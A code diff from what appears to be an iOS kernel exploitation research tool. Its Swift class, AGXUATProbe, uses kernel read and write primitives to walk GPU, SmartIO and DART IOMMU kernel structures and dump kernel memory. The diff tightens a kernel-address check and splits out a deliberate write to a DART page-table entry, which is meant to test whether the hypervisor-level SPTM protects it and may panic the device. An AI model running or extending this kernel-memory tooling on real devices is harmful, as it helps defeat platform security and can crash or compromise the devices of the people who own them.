@@ -124,6 +124,7 @@ final class AGXUATProbe {
     private var ioObjectRelease: IOObjectReleaseFn?
     private var ioRegistryEntryGetName: IORegistryEntryGetNameFn?
     private var machPortKobject: MachPortKobjectFn?
+    private var dartCandidates: [UInt64] = []
 
     init(emit: @escaping (String) -> Void) {
         self.emit = emit
@@ -211,9 +212,10 @@ final class AGXUATProbe {
             agxObjectGraph(vaA: vaA, vaB: vaB)
             agxUATWalk(vaA: vaA, vaB: vaB, vaC: vaC)
             agxTTBR1Search(a: a, vaA: vaA, mA: K.markerA)
-            smartIOProbe()
             smartIOFirmwareSegments()
             smartIODARTRoute()
+            smartIOProbe()
+            smartIODARTWriteTest()
             // smartIOFirmwareScan()  // disabled: physmap alias has holes; reading one panics
             emit("DIAG: done")
             return
@@ -1023,12 +1025,12 @@ final class AGXUATProbe {
             if svc == 0 { continue }
             let kobj = task_get_ipc_port_kobject(ds_get_our_task(), svc)
             emit(String(format: "SIO: %@ kobj=0x%llx", name, kobj))
-            guard isKernelPtr(kobj) else { continue }
+            guard plausibleKernelVA(kobj) else { continue }
             dumpWords(kobj, 0x80, label: "SIO.\(name)")
             for (tag, off) in offs {
                 let p = ds_kreadptr(kobj &+ off)
                 emit(String(format: "SIO: %@%@=0x%llx", name, tag, p))
-                if isKernelPtr(p) {
+                if plausibleKernelVA(p) {
                     let hdr = kread32(p)
                     emit(String(format: "SIO: %@%@[0]=0x%x", name, tag, hdr))
                     if hdr == 0xfeedfacf || hdr == 0xcffaedfe {
@@ -1041,7 +1043,7 @@ final class AGXUATProbe {
                                          ("+0x30", 0x30), ("+0x38", 0x38)] {
                             let q = ds_kreadptr(p &+ o2)
                             emit(String(format: "SIO: ep%@=0x%llx", t2, q))
-                            if isKernelPtr(q) {
+                            if plausibleKernelVA(q) {
                                 dumpWords(q, 0x40, label: "SIO.ep\(t2)")
                             }
                         }
@@ -1063,13 +1065,13 @@ final class AGXUATProbe {
         let svc = ioServiceGetMatchingService?(0, m) ?? 0
         guard svc != 0 else { emit("SEG: no service"); return }
         let kobj = task_get_ipc_port_kobject(ds_get_our_task(), svc)
-        guard isKernelPtr(kobj) else { emit("SEG: bad kobj"); return }
+        guard plausibleKernelVA(kobj) else { emit("SEG: bad kobj"); return }
         let ep = ds_kreadptr(kobj &+ 0x98)
         emit(String(format: "SEG: ep=0x%llx", ep))
-        guard isKernelPtr(ep) else { return }
+        guard plausibleKernelVA(ep) else { return }
         let segobj = ds_kreadptr(ep &+ 0x10)
         emit(String(format: "SEG: segobj=0x%llx", segobj))
-        guard isKernelPtr(segobj) else { return }
+        guard plausibleKernelVA(segobj) else { return }
         // Only the first 0x40 bytes of the segment object (two 16-byte entries).
         for k in 0..<8 {
             let q = kread64(segobj &+ UInt64(k * 8))
@@ -1114,7 +1116,7 @@ final class AGXUATProbe {
         var iter: UInt32 = 0
         guard getServices(0, m, &iter) == 0 else { emit("DART: iterator failed"); return }
         var seen = 0
-        var candidates: [UInt64] = []
+        dartCandidates.removeAll()
         while seen < 64 {
             let svc = ioIteratorNext?(iter) ?? 0
             if svc == 0 { break }
@@ -1124,7 +1126,7 @@ final class AGXUATProbe {
             let name = nameBuf.withUnsafeBufferPointer { String(cString: $0.baseAddress!) }
             let kobj = task_get_ipc_port_kobject(ds_get_our_task(), svc)
             emit(String(format: "DART: svc=0x%x %@ kobj=0x%llx", svc, name, kobj))
-            if isKernelPtr(kobj) {
+            if plausibleKernelVA(kobj) {
                 let ninst = kread32(kobj &+ 0x9b4)
                 let arr = kread64(kobj &+ 0xc98)
                 let alloc = kread64(kobj &+ 0xc50)
@@ -1143,7 +1145,7 @@ final class AGXUATProbe {
                                     i, f0, f1, pt, f3))
                         if plausibleKernelVA(pt) {
                             rawDumpWords(pt, 0x40, label: "DART.pt\(i)")
-                            if name.contains("sio") { candidates.append(pt) }
+                            if name.contains("sio") { dartCandidates.append(pt) }
                         }
                     }
                 }
@@ -1151,12 +1153,14 @@ final class AGXUATProbe {
             _ = ioObjectRelease?(svc)
         }
         _ = ioObjectRelease?(iter)
-        emit("DART: done services=\(seen) sioTables=\(candidates.count)")
+        emit("DART: done services=\(seen) sioTables=\(dartCandidates.count)")
+    }
 
-        // No-op write to the first SIO page-table entry. If SPTM owns the
-        // DART tables this raises a write-permission fault (panic); all of
-        // the above is already persisted to the log.
-        for pt in candidates {
+    /// Final, deliberate write test: a no-op write to the first SIO DART
+    /// page-table entry. If SPTM owns the tables this raises a
+    /// write-permission fault (panic); all prior probe output is on disk.
+    private func smartIODARTWriteTest() {
+        for pt in dartCandidates {
             let orig = kread64(pt)
             if orig == 0 { continue }
             emit(String(format: "DART: no-op write pt=0x%llx orig=0x%llx", pt, orig))
@@ -1226,7 +1230,7 @@ final class AGXUATProbe {
     }
 
     private func dumpWords(_ addr: UInt64, _ len: Int, label: String) {
-        guard isKernelPtr(addr) else { emit("\(label): not kernel"); return }
+        guard plausibleKernelVA(addr) else { emit("\(label): not kernel"); return }
         var d = ""
         var off = 0
         while off < len {
@@ -1577,10 +1581,12 @@ final class AGXUATProbe {
     }
 
     /// Structural kernel-VA test that does not depend on `ds_isvalid` (which
-    /// rejects valid 0xffffffde... heap pointers on this build).
+    /// accepts addresses in the unmapped 0xffffffc... gap on this build).
+    /// The panic zone map starts at ~0xffffffdc..., so use 0xffffffd8... as a
+    /// conservative floor; require 8-byte alignment.
     private func plausibleKernelVA(_ value: UInt64) -> Bool {
         (value & 0x7) == 0 &&
-            value >= 0xffff_fe00_0000_0000 &&
+            value >= 0xffff_ffd8_0000_0000 &&
             value < 0xffff_ffff_ffff_ffff
     }
 
